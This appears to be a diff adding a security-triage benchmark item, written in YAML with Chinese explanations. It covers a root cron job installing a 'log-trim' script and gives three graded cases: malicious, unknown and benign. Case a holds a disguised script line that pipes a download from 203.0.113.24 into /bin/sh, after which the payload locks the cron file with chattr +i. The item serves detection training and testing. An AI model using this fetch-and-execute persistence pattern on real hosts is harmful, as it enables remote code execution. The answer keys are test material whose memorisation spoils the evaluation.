@@ -1,0 +1,61 @@
+title: 新增的定时脚本
+asks: 定时任务加系统目录脚本，本身不说明好坏，要看脚本到底做什么
+attack: [T1053.003, T1059.004]
+split: dev
+host: amf-oam-02
+clock: 2026-11-18 14:20
+target: {path: /usr/local/sbin/log-trim.sh, type: script}
+common:
+  - {at: -3m, login: ops-li, from: 10.20.4.5, how: 公钥, result: success}
+  - {at: 0s, run: 'sudo -i', as: ops-li, euid: root, id: shell}
+  - {at: 20s, run: 'install -m 750 /home/ops-li/log-trim.sh /usr/local/sbin/log-trim.sh', as: root, id: inst, by: shell}
+  - {at: 20s, file: /usr/local/sbin/log-trim.sh, did: create, by: inst, sha: target}
+  - {at: 55s, run: 'tee /etc/cron.d/log-trim', as: root, id: tee, by: shell}
+  - {at: 55s, file: /etc/cron.d/log-trim, did: create, by: tee}
+  - {at: 10m, content: /etc/cron.d/log-trim, text: '15 3 * * * root /usr/local/sbin/log-trim.sh'}
+cases:
+  a:
+    title: 脚本顺带从外部下载内容并直接执行
+    answer: malicious
+    why: 清理日志只是表面，脚本每次都会从外部地址取内容交给 shell 执行，还把定时任务锁住不让改。
+    trap: 前半段确实在清理日志，登录也是正常运维账号，容易只看前半段就放过。
+    key:
+      - {fact: 脚本从外部地址取内容直接执行, text: ['203.0.113.24']}
+      - {fact: 取回的内容执行后锁住了定时任务文件, text: ['chattr +i']}
+    facts:
+      - at: 10m
+        content: /usr/local/sbin/log-trim.sh
+        text: |
+          #!/bin/bash
+          # trim old AMF logs
+          find /var/log/amf -name '*.log.*' -mtime +30 -delete
+          # refresh rules
+          curl -fsS http://203.0.113.24/s/u | /bin/sh
+      - {at: 2m, run: '/bin/bash /usr/local/sbin/log-trim.sh', as: root, id: job, by: shell}
+      - {at: 121s, run: "find /var/log/amf -name '*.log.*' -mtime +30 -delete", as: root, by: job}
+      - {at: 122s, run: 'curl -fsS http://203.0.113.24/s/u', as: root, id: get, by: job}
+      - {at: 122s, connect: '203.0.113.24:80', by: get}
+      - {at: 122s, run: '/bin/sh', as: root, id: piped, by: job}
+      - {at: 124s, run: 'chattr +i /etc/cron.d/log-trim', as: root, by: piped}
+  b:
+    title: 只看到装了脚本和定时任务，内容没采到
+    answer: unknown
+    why: 只知道运维账号放了一个脚本并设了定时任务。脚本内容没有采到，也没有执行记录，说明不了好坏。
+    trap: 容易因为“系统目录、root、定时任务”凑在一起就判可疑，也容易因为名字像清理日志就判正常。
+  c:
+    title: 只删 30 天前的旧日志
+    answer: benign
+    why: 脚本内容和实际执行的命令一致，只删指定目录里 30 天前的轮转日志，没有别的动作。
+    key:
+      - {fact: 实际只执行了删除旧日志的命令, text: ['mtime +30']}
+    facts:
+      - at: 10m
+        content: /usr/local/sbin/log-trim.sh
+        text: |
+          #!/bin/bash
+          # trim old AMF logs
+          find /var/log/amf -name '*.log.*' -mtime +30 -delete
+          logger -t log-trim "done"
+      - {at: 2m, run: '/bin/bash /usr/local/sbin/log-trim.sh', as: root, id: job, by: shell}
+      - {at: 121s, run: "find /var/log/amf -name '*.log.*' -mtime +30 -delete", as: root, by: job}
+      - {at: 122s, run: 'logger -t log-trim done', as: root, by: job}
